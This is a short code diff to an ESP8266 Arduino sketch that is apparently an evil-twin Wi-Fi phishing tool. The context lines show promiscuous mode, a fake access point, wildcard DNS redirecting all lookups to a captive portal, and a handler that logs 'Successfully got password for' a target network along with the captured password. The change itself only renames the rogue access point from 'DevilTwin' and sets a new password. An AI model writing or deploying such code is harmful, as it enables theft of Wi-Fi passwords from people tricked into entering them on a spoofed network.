@@ -1,3 +1,4 @@
+
 #include <Arduino.h>
 #include <ESP8266WiFi.h>
 #include <DNSServer.h>
@@ -41,7 +42,7 @@ void setup() {
   WiFi.mode(WIFI_AP_STA);
   wifi_promiscuous_enable(1);
   WiFi.softAPConfig(IPAddress(192, 168, 4, 1) , IPAddress(192, 168, 4, 1) , IPAddress(255, 255, 255, 0));
-  WiFi.softAP("DevilTwin", "12345678");
+  WiFi.softAP("SARTZ_WIFI", "AIVAN3282009");
   dnsServer.start(53, "*", IPAddress(192, 168, 4, 1));
 
   webServer.on("/", handleIndex);
@@ -82,7 +83,7 @@ void handleResult() {
     int n = WiFi.softAPdisconnect (true);
     Serial.println(String(n));
     WiFi.softAPConfig(IPAddress(192, 168, 4, 1) , IPAddress(192, 168, 4, 1) , IPAddress(255, 255, 255, 0));
-    WiFi.softAP("DevilTwin", "12345678");
+    WiFi.softAP("SARTZ_WIFI", "AIVAN3282009");
     dnsServer.start(53, "*", IPAddress(192, 168, 4, 1));
     _correct = "Successfully got password for: " + _selectedNetwork.ssid + " Password: " + _tryPassword;
     Serial.println("Good password was entered !");
